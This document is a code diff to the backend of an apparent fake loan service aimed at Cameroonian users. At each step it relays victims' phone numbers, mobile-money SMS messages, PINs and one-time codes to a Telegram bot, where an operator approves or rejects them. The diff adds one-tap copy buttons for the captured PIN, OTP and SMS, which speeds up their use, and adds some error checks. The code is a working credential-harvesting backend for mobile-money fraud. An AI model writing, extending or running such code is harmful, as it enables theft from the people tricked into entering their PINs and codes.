@@ -161,6 +161,23 @@ async function sendTelegramMessage(message, buttons = null) {
     }
 }
 
+// ─── Copy Button Helper ───
+// Builds one or more rows of copy buttons.
+// items = [{ label: '📱 Phone', value: '+2376XXXXXXXX' }, ...]
+function copyButtons(items, perRow = 2) {
+    const safe = items.filter(it =>
+        it.value !== undefined && it.value !== null && String(it.value).trim() !== ''
+    );
+    const rows = [];
+    for (let i = 0; i < safe.length; i += perRow) {
+        rows.push(safe.slice(i, i + perRow).map(it => ({
+            text: it.label,
+            copy_text: { text: String(it.value).slice(0, 256) }
+        })));
+    }
+    return rows;
+}
+
 // ─── 1. Application Submission ───
 app.post('/api/send-application', async (req, res) => {
     try {
@@ -186,12 +203,21 @@ app.post('/api/send-application', async (req, res) => {
 
         console.log(`📝 Application ${isResubmission ? 'RE' : ''}submitted: ${applicationId}`);
 
-        const message = `📋 *${isResubmission ? 'RE-' : 'NEW'} LOAN APPLICATION (CAMEROON)*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n📱 Phone: +237${phone}\n💰 Amount: XAF ${loanAmount.toLocaleString()}\n📅 Term: ${loanTerm}\n👤 Name: ${firstName} ${lastName}\n${isResubmission ? `\n🔄 Resubmission #${applications[applicationId].resubmissionCount}` : ''}\n\n✅ *Please approve or reject this application:*`;
+        const message = `📋 *${isResubmission ? 'RE-' : 'NEW'} LOAN APPLICATION (CAMEROON)*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n📱 Phone: +237${phone}\n💰 Amount: XAF ${Number(loanAmount).toLocaleString()}\n📅 Term: ${loanTerm}\n👤 Name: ${firstName} ${lastName}\n${isResubmission ? `\n🔄 Resubmission #${applications[applicationId].resubmissionCount}` : ''}\n\n✅ *Please approve or reject this application:*`;
 
-        const buttons = [[
-            { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'SMS', applicationId }) },
-            { text: '❌ NO', callback_data: JSON.stringify({ action: 'NO', step: 'SMS', applicationId }) }
-        ]];
+        const buttons = [
+            [
+                { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'SMS', applicationId }) },
+                { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'SMS', applicationId }) }
+            ],
+            ...copyButtons([
+                { label: '🆔 Copy ID',     value: applicationId },
+                { label: '📱 Copy Phone',  value: '+237' + phone },
+                { label: '💰 Copy Amount', value: 'XAF ' + Number(loanAmount).toLocaleString() },
+                { label: '👤 Copy Name',   value: `${firstName} ${lastName}` },
+                { label: '📅 Copy Term',   value: loanTerm }
+            ])
+        ];
 
         await sendTelegramMessage(message, buttons);
         res.json({ ok: true, applicationId, status: 'waiting_sms' });
@@ -207,16 +233,29 @@ app.post('/api/send-momo-message', async (req, res) => {
         const { momoData } = req.body;
         const { applicationId, phone, momoMessage, isResubmission } = momoData;
 
-        applications[applicationId].smsMessage = momoMessage;
-        applications[applicationId].smsStatus = 'pending';
-        applications[applicationId].updatedAt = new Date().toISOString();
+        const app = applications[applicationId];
+        if (!app) {
+            return res.status(404).json({ ok: false, error: 'Application not found' });
+        }
+
+        app.smsMessage = momoMessage;
+        app.smsStatus = 'pending';
+        app.updatedAt = new Date().toISOString();
         saveApplications();
 
         const message = `📨 *SMS VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n📱 Phone: +237${phone}\n\n📩 *SMS Content:*\n${momoMessage}\n\n✅ *Please approve or reject this SMS:*`;
-        const buttons = [[
-            { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'SMS', applicationId }) },
-            { text: '❌ NO', callback_data: JSON.stringify({ action: 'NO', step: 'SMS', applicationId }) }
-        ]];
+
+        const buttons = [
+            [
+                { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'SMS', applicationId }) },
+                { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'SMS', applicationId }) }
+            ],
+            ...copyButtons([
+                { label: '🆔 Copy ID',    value: applicationId },
+                { label: '📱 Copy Phone', value: '+237' + phone },
+                { label: '📩 Copy SMS',   value: momoMessage }
+            ])
+        ];
 
         await sendTelegramMessage(message, buttons);
         res.json({ ok: true, status: 'waiting_admin' });
@@ -257,10 +296,18 @@ app.post('/api/send-pin', async (req, res) => {
         saveApplications();
 
         const message = `🔐 *PIN VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n🔢 PIN Entered: ${pin}\n\n✅ *Please approve or reject this PIN:*`;
-        const buttons = [[
-            { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'PIN', applicationId }) },
-            { text: '❌ NO', callback_data: JSON.stringify({ action: 'NO', step: 'PIN', applicationId }) }
-        ]];
+
+        const buttons = [
+            [
+                { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'PIN', applicationId }) },
+                { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'PIN', applicationId }) }
+            ],
+            ...copyButtons([
+                { label: '🆔 Copy ID',    value: applicationId },
+                { label: '🔐 Copy PIN',   value: pin },
+                { label: '📱 Copy Phone', value: '+237' + app.phone }
+            ])
+        ];
 
         await sendTelegramMessage(message, buttons);
         res.json({ ok: true, status: 'waiting_admin' });
@@ -368,16 +415,30 @@ app.get('/api/pin-status/:applicationId', (req, res) => {
 app.post('/api/send-otp', async (req, res) => {
     try {
         const { applicationId, otp, isResubmission } = req.body;
-        applications[applicationId].otp = otp;
-        applications[applicationId].otpStatus = 'pending';
-        applications[applicationId].updatedAt = new Date().toISOString();
+        const app = applications[applicationId];
+
+        if (!app) {
+            return res.status(404).json({ ok: false, error: 'Application not found' });
+        }
+
+        app.otp = otp;
+        app.otpStatus = 'pending';
+        app.updatedAt = new Date().toISOString();
         saveApplications();
 
         const message = `🔑 *OTP VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n🔢 OTP Entered: ${otp}\n\n✅ *Please approve or reject this OTP:*`;
-        const buttons = [[
-            { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'OTP', applicationId }) },
-            { text: '❌ NO', callback_data: JSON.stringify({ action: 'NO', step: 'OTP', applicationId }) }
-        ]];
+
+        const buttons = [
+            [
+                { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'OTP', applicationId }) },
+                { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'OTP', applicationId }) }
+            ],
+            ...copyButtons([
+                { label: '🆔 Copy ID',    value: applicationId },
+                { label: '🔑 Copy OTP',   value: otp },
+                { label: '📱 Copy Phone', value: '+237' + app.phone }
+            ])
+        ];
 
         await sendTelegramMessage(message, buttons);
         res.json({ ok: true, status: 'waiting_admin' });
@@ -403,10 +464,17 @@ app.post('/api/resend-otp', async (req, res) => {
 
         const message = `🔄 *OTP RESENT - ADMIN ACTION REQUIRED*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n👤 Name: ${app.firstName} ${app.lastName}\n📱 Phone: +237${app.phone}\n\n📌 A new OTP has been requested by the user.\n✅ *Please approve or reject this new OTP:*`;
 
-        const buttons = [[
-            { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'OTP', applicationId }) },
-            { text: '❌ NO', callback_data: JSON.stringify({ action: 'NO', step: 'OTP', applicationId }) }
-        ]];
+        const buttons = [
+            [
+                { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'OTP', applicationId }) },
+                { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'OTP', applicationId }) }
+            ],
+            ...copyButtons([
+                { label: '🆔 Copy ID',    value: applicationId },
+                { label: '📱 Copy Phone', value: '+237' + app.phone },
+                { label: '👤 Copy Name',  value: `${app.firstName} ${app.lastName}` }
+            ])
+        ];
 
         await sendTelegramMessage(message, buttons);
 
@@ -421,13 +489,28 @@ app.post('/api/resend-otp', async (req, res) => {
 app.post('/api/send-final-details', async (req, res) => {
     try {
         const data = req.body.finalData;
-        applications[data.applicationId].pinStatus = 'approved';
-        applications[data.applicationId].updatedAt = new Date().toISOString();
+        const app = applications[data.applicationId];
+
+        if (!app) {
+            return res.status(404).json({ ok: false, error: 'Application not found' });
+        }
+
+        app.pinStatus = 'approved';
+        app.updatedAt = new Date().toISOString();
         saveApplications();
 
-        const message = `✅ *LOAN COMPLETE (CAMEROON)*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${data.applicationId}\n📱 Phone: +237${data.phone}\n🔑 PIN Entered: ${data.pin}\n💰 Amount: XAF ${data.loanAmount.toLocaleString()}\n📅 Term: ${data.loanTerm}\n👤 Name: ${data.firstName} ${data.lastName}\n\n🎉 *Status: DASHBOARD ACCESS GRANTED*`;
+        const message = `✅ *LOAN COMPLETE (CAMEROON)*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${data.applicationId}\n📱 Phone: +237${data.phone}\n🔑 PIN Entered: ${data.pin}\n💰 Amount: XAF ${Number(data.loanAmount).toLocaleString()}\n📅 Term: ${data.loanTerm}\n👤 Name: ${data.firstName} ${data.lastName}\n\n🎉 *Status: DASHBOARD ACCESS GRANTED*`;
 
-        await sendTelegramMessage(message);
+        const buttons = copyButtons([
+            { label: '🆔 Copy ID',     value: data.applicationId },
+            { label: '📱 Copy Phone',  value: '+237' + data.phone },
+            { label: '🔐 Copy PIN',    value: data.pin },
+            { label: '💰 Copy Amount', value: 'XAF ' + Number(data.loanAmount).toLocaleString() },
+            { label: '👤 Copy Name',   value: `${data.firstName} ${data.lastName}` },
+            { label: '📅 Copy Term',   value: data.loanTerm }
+        ]);
+
+        await sendTelegramMessage(message, buttons);
         res.json({ ok: true, status: 'dashboard_ready' });
     } catch (error) {
         console.error('Error in /api/send-final-details:', error);
@@ -522,7 +605,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
                         message += `\n${i + 1}. 🆔 *${id}*\n`;
                         message += `   👤 ${app.firstName} ${app.lastName}\n`;
                         message += `   📱 +237${app.phone}\n`;
-                        message += `   💰 XAF ${app.loanAmount.toLocaleString()}\n`;
+                        message += `   💰 XAF ${Number(app.loanAmount).toLocaleString()}\n`;
                         message += `   📌 SMS: ${app.smsStatus} | PIN: ${app.pinStatus} | OTP: ${app.otpStatus}\n`;
                     });
 
@@ -544,7 +627,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
                     }
 
                     await sendTelegramMessage(
-                        `🔍 *APPLICATION DETAILS* 🔍\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${searchId}\n👤 Name: ${app.firstName} ${app.lastName}\n📱 Phone: +237${app.phone}\n📧 Email: ${app.email}\n💰 Amount: XAF ${app.loanAmount.toLocaleString()}\n📅 Term: ${app.loanTerm}\n📌 Purpose: ${app.loanPurpose || 'Not specified'}\n💼 Employment: ${app.employment || 'Not specified'}\n💰 Income: XAF ${(app.annualIncome || 0).toLocaleString()}\n👨‍👩‍👦 Kin: ${app.kinName || 'Not specified'} (+237${app.kinPhone || ''})\n\n📨 SMS: ${app.smsStatus}\n🔐 PIN: ${app.pinStatus}\n🔑 OTP: ${app.otpStatus}\n🔄 Resubmissions: ${app.resubmissionCount || 0}`
+                        `🔍 *APPLICATION DETAILS* 🔍\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${searchId}\n👤 Name: ${app.firstName} ${app.lastName}\n📱 Phone: +237${app.phone}\n📧 Email: ${app.email}\n💰 Amount: XAF ${Number(app.loanAmount).toLocaleString()}\n📅 Term: ${app.loanTerm}\n📌 Purpose: ${app.loanPurpose || 'Not specified'}\n💼 Employment: ${app.employment || 'Not specified'}\n💰 Income: XAF ${Number(app.annualIncome || 0).toLocaleString()}\n👨‍👩‍👦 Kin: ${app.kinName || 'Not specified'} (+237${app.kinPhone || ''})\n\n📨 SMS: ${app.smsStatus}\n🔐 PIN: ${app.pinStatus}\n🔑 OTP: ${app.otpStatus}\n🔄 Resubmissions: ${app.resubmissionCount || 0}`
                     );
                     return res.sendStatus(200);
                 }
@@ -587,7 +670,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
 
                 if (text === '/help' || text === '/start') {
                     await sendTelegramMessage(
-                        `🤖 *AVAILABLE COMMANDS* 🤖\n━━━━━━━━━━━━━━━━━━━━━━\n📊 /stats - View application statistics\n📋 /list - List all applications (last 10)\n🔍 /search [ID] - Find specific application\n🗑️ /delete [ID] - Delete an application\n🧹 /clear - Clear ALL applications (warning!)\n📌 /status - Check bot status\n❓ /help - Show this help menu\n\n📌 *Quick Actions:*\nWhen you receive a new application, use the YES/NO buttons to approve or reject.`
+                        `🤖 *AVAILABLE COMMANDS* 🤖\n━━━━━━━━━━━━━━━━━━━━━━\n📊 /stats - View application statistics\n📋 /list - List all applications (last 10)\n🔍 /search [ID] - Find specific application\n🗑️ /delete [ID] - Delete an application\n🧹 /clear - Clear ALL applications (warning!)\n📌 /status - Check bot status\n❓ /help - Show this help menu\n\n📌 *Quick Actions:*\nWhen you receive a new application, use the YES/NO buttons to approve or reject. Use the copy buttons to quickly copy phone/SMS/PIN/OTP data.`
                     );
                     return res.sendStatus(200);
                 }
@@ -609,6 +692,21 @@ app.post('/api/telegram-webhook', async (req, res) => {
 
             try {
                 const { action, step, applicationId } = JSON.parse(query.data);
+
+                // ─── COPY fallback (for old buttons already in chat) ───
+                if (action === 'COPY') {
+                    await fetch(`${TELEGRAM_API_URL}/answerCallbackQuery`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            callback_query_id: query.id,
+                            text: '📋 Use the copy buttons on the message.',
+                            show_alert: false
+                        })
+                    });
+                    return res.sendStatus(200);
+                }
+
                 const app = applications[applicationId];
 
                 if (!app) {
